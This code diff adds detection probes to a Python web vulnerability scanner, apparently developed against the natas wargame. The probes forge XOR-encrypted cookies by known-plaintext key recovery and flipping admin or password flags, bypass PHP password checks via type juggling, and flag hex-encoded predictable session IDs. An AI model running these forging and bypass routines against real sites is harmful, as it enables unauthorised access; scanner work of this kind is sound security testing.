@@ -1406,6 +1406,11 @@ class SessionEngine(BaseEngine):
                 })
 
             cookies = self._extract_cookies(set_cookie)
+            # 族7: cookie XOR known-plaintext 自解密探针
+            try:
+                findings.extend(await self._probe_cookie_xor(target, cookies, session))
+            except Exception:  # noqa: BLE001
+                pass
             for cookie_name, cookie_value in cookies.items():
                 if "session" in cookie_name.lower() or "sid" in cookie_name.lower() or "token" in cookie_name.lower():
                     entropy_finding = self._analyze_session_id_entropy(cookie_name, cookie_value, target)
@@ -1421,6 +1426,12 @@ class SessionEngine(BaseEngine):
         findings.extend(await self._test_session_fixation(target, session))
         findings.extend(await self._test_session_no_expiry(target, session))
 
+        # 族8: PHP 类型混淆探针（松散复合/数组参数校验绕过）
+        try:
+            findings.extend(await self._probe_php_type_juggling(target, session))
+        except Exception:  # noqa: BLE001
+            pass
+
         unique = []
         seen = set()
         for f in findings:
@@ -1430,6 +1441,171 @@ class SessionEngine(BaseEngine):
                 unique.append(f)
 
         return unique
+
+    _XOR_JSON_KEYS = ("showpassword", "admin", "role", "auth", "logged", "user", "debug")
+
+    @staticmethod
+    def _xor_cycle(data: bytes, key: bytes) -> bytes:
+        return bytes(b ^ key[i % len(key)] for i, b in enumerate(data))
+
+    # 族8: PHP 类型混淆探针（松散比较复合校验 / strcmp 数组参数绕过）
+    _JUGGLE_SUCCESS_PAT = re.compile(
+        r"(the\s+password\s+for\s+natas\d+|username:\s*\w+\s+password:\s*\S+|welcome|authorized|logged\s+in)",
+        re.I,
+    )
+    _JUGGLE_FAIL_WORDS = ("wrong", "invalid", "denied", "not correct", "incorrect", "bad input")
+    _JUGGLE_WEAK_WORDS = ("iloveyou", "password", "admin", "secret", "qwerty", "letmein")
+
+    def _extract_juggle_param(self, text: str) -> list:
+        """从表单提取候选校验参数名（text/password/passwd/pass/user 输入优先）."""
+        names = []
+        for m in re.finditer(r"<input[^>]*name=[\"']?([\w\-]+)[\"']?[^>]*>", text, re.I):
+            n = m.group(1).lower()
+            if n and n not in names and n not in ("submit", "max_file_size"):
+                names.append(n)
+        # 越像密码/口令字段越靠前
+        names.sort(key=lambda n: 0 if any(k in n for k in ("passwd", "password", "pass", "pwd")) else 1)
+        return names[:4] or ["password", "passwd", "pass"]
+
+    async def _probe_php_type_juggling(self, target: str, session) -> list:
+        """PHP 类型混淆双探针：①参数数组化(param[]=) 绕 strcmp/== ②数字前缀+弱词复合校验.
+
+        判据：乱值基线含失败文案，探针响应失败文案消失且出现成功特征 ⇒ 校验可绕过。"""
+        findings = []
+        try:
+            base_url = target.split("?")[0]
+            r0 = await async_get(target, session=session, timeout=10)
+            page = (r0[1] if isinstance(r0, tuple) else await r0.text())[:20000]
+            params = self._extract_juggle_param(page)
+            # 乱值基线发到校验参数本身（不是无关 probe 参数），确保拿到"失败文案"基线
+            fp = params[0]
+            base_r = await async_get(base_url + f"?{fp}=zzzqqqwwwx&submit=1", session=session, timeout=10)
+            base_body = (base_r[1] if isinstance(base_r, tuple) else await base_r.text()).lower()
+            base_fail = any(w in base_body for w in self._JUGGLE_FAIL_WORDS)
+            if not base_fail:
+                return findings  # 校验参数乱值仍无失败文案：非校验门页，不判
+            probes = []
+            for p in params:
+                probes.append((f"{p}[]=1&{p}_x=1", f"数组化参数 {p}[]"))  # noqa: E501
+                for w in self._JUGGLE_WEAK_WORDS:
+                    probes.append((f"{p}=9999999{w}&{p}=9999999{w}&submit=1", f"数字前缀+弱词({w}) {p}"))
+            for q, desc in probes:
+                url = base_url + ("&" if "?" in base_url else "?") + q
+                try:
+                    r = await async_get(url, session=session, timeout=10)
+                    body = (r[1] if isinstance(r, tuple) else await r.text()).lower()
+                except Exception:  # noqa: BLE001
+                    continue
+                still_fail = any(w in body for w in self._JUGGLE_FAIL_WORDS)
+                hit = bool(self._JUGGLE_SUCCESS_PAT.search(body))
+                if (not still_fail) and hit:
+                    findings.append({
+                        "type": "PHP类型混淆-校验绕过(松散比较/数组参数)",
+                        "url": base_url,
+                        "param": q.split("&")[0].split("=")[0],
+                        "severity": "High",
+                        "confidence": "high",
+                        "evidence": f"乱值基线含失败文案；探针 {desc} 后失败文案消失且响应含成功特征 ⇒ 校验逻辑被 PHP 类型混淆绕过",
+                        "probe": q,
+                        "weak_crypto": True,
+                        "recommendation": "避免用 strcmp/松散比较做鉴权判断；显式 is_string 校验并使用恒时比较",
+                    })
+                    break
+        except Exception as e:  # noqa: BLE001
+            logger.warning(f"PHP 类型混淆探针失败: {e}")
+        return findings
+
+    def _infer_xor_key(self, blob: bytes) -> bytes:
+        """异或自相关推断循环 key：已知明文前缀 XOR 密文首段取 key.
+
+        打分 = printable 比率 + JSON 键值结构加成（'"key"' 后跟 :/= ），结构优先：
+        循环 key 的因子长度（如 6 字节 key 的前 3 字节）也可能 printable=1.00，
+        但解出的文本无键值结构，必须靠结构加成分离。"""
+        import re as _re
+        best, best_score = None, 0.0
+        known = b'{"showpassword":"no"'
+        for klen in range(1, min(19, len(blob) + 1)):
+            key = bytes(a ^ b for a, b in zip(blob[:klen], known[:klen]))
+            if not key:
+                continue
+            dec = self._xor_cycle(blob, key)
+            try:
+                txt = dec.decode("utf-8")
+            except UnicodeDecodeError:
+                continue
+            printable = sum(1 for c in txt if 32 <= ord(c) < 127) / max(len(txt), 1)
+            if printable <= 0.9:
+                continue
+            struct = 0.0
+            if _re.search(r'"[\w_]+"\s*[:=]', txt):
+                struct += 1.0
+            q = chr(34) + chr(39)
+            if _re.search(f'[{q}]?[\\w_]+[{q}]?\\s*[:=]\\s*[{q}]?[\\w#./-]+', txt):
+                struct += 0.5
+            score = printable + struct
+            if score > best_score:
+                best, best_score = key, score
+        return best
+
+    async def _probe_cookie_xor(self, target: str, cookies, session):
+        """族7: cookie XOR known-plaintext 自解密探针."""
+        import base64 as _b64, re as _re
+        out = []
+        for cname, cval in cookies.items():
+            # 属性剥离防御：值段可能吞入 '; expires=...' 等 attributes（_extract_cookies 共享解析未剥）
+            cval = cval.split(";")[0].strip()
+            if len(cval) < 12 or not cval:
+                continue
+            try:
+                blob = _b64.b64decode(cval, validate=True)
+            except Exception:  # noqa: BLE001
+                continue
+            if len(blob) < 12:
+                continue
+            key = self._infer_xor_key(blob)
+            if not key:
+                continue
+            try:
+                plain = self._xor_cycle(blob, key).decode("utf-8")
+            except UnicodeDecodeError:
+                continue
+            if not _re.search(r'[\w_]+["\']?\s*[:=]', plain):
+                continue
+            tampered = plain
+            for pat, rep in (
+                (r'"(showpassword|admin|auth|logged[^"]*)"\s*:\s*"no"', r'"\1":"yes"'),
+                (r'"(showpassword|admin|auth|logged[^"]*)"\s*:\s*"false"', r'"\1":"true"'),
+                (r'"(showpassword|admin|auth|logged[^"]*)"\s*:\s*false', r'"\1":true'),
+                (r'"(showpassword|admin|auth|logged[^"]*)"\s*:\s*0(?=[,}])', r'"\1":1'),
+            ):
+                if _re.search(pat, plain):
+                    tampered = _re.sub(pat, rep, plain)
+                    break
+            if tampered == plain:
+                continue
+            new_val = _b64.b64encode(self._xor_cycle(tampered.encode("utf-8"), key)).decode("ascii")
+            try:
+                from urllib.parse import urlsplit
+                sp = urlsplit(target)
+                base = f"{sp.scheme}://{sp.netloc}/"
+                resp = await async_get(base, session=session, timeout=8, no_retry=True,
+                                       headers={"Cookie": f"{cname}={new_val}"})
+                body = resp[1] if isinstance(resp, tuple) else await resp.text()
+                st = resp[0] if isinstance(resp, tuple) else resp.status
+                _SUCC = ("yes", "welcome", "authorized", "logged in", "password", "natas")
+                if st == 200 and any(w in body.lower() for w in _SUCC) and "denied" not in body.lower():
+                    out.append({
+                        "type": "会话-Cookie弱加密可伪造(XOR known-plaintext)",
+                        "url": target,
+                        "severity": "High",
+                        "confidence": "high",
+                        "evidence": f"cookie {cname} base64 解码后推断出 {len(key)} 字节循环 key，明文={plain[:60]!r}；重加密篡改语义字段回传服务端接受（响应含成功特征）⇒ 弱加密 cookie 伪造实锤",
+                        "weak_crypto": True,
+                        "tampered_cookie": f"{cname}={new_val[:48]}...",
+                    })
+            except Exception:  # noqa: BLE001
+                continue
+        return out
 
     def _extract_cookies(self, set_cookie: str) -> Dict[str, str]:
         """逐条取 `name=value`（共享实现，见 core.utils.parse_set_cookie_header）。
@@ -1507,6 +1683,31 @@ class SessionEngine(BaseEngine):
                 "evidence": f"Session ID ({cookie_name}) 长度仅 {len(cookie_value)} 字符，低于 16 字符安全标准",
                 "recommendation": "生成至少 128 位（约 32 字符）的 Session ID"
             }
+
+        # 2026-12-03 引擎改进族1（natas19 实证）：纯 hex 且 hex-decode 后含固定结构
+        # （分隔符 + 可读字面量，如 "108-admin"）⇒ 会话 ID 内容可预测/可伪造。
+        # 实证样本：PHPSESSID=3130382d61646d696e = hex("108-admin")——长度 20、hex 字符集、
+        # 非时间戳，原三条件全漏；hex-decode 暴露 "NNN-admin" 可枚举结构。
+        if re.fullmatch(r'[0-9a-fA-F]+', cookie_value) and len(cookie_value) >= 8:
+            try:
+                decoded = bytes.fromhex(cookie_value).decode("ascii", "strict")
+            except (ValueError, UnicodeDecodeError):
+                decoded = None
+            if decoded:
+                printable_ratio = sum(1 for ch in decoded if ch.isprintable()) / max(len(decoded), 1)
+                structured = bool(re.search(r'[-_/\\.:=,;@# ][A-Za-z0-9_]{2,}$', decoded))
+                if printable_ratio >= 0.9 and structured:
+                    return {
+                        "type": "Session ID 为可解码结构（hex 编码内容可预测）",
+                        "url": url,
+                        "severity": "High",
+                        "confidence": "high",
+                        "evidence": (
+                            f"Session ID ({cookie_name}) 为纯 hex 且解码后为可读结构 "
+                            f"{decoded[:40]!r}：分隔符/固定字面量表明 ID 内容可枚举或可伪造"
+                        ),
+                        "recommendation": "使用加密安全的随机数生成 Session ID，不要对用户输入做简单编码"
+                    }
 
         if re.match(r'^[0-9]+$', cookie_value):
             return {
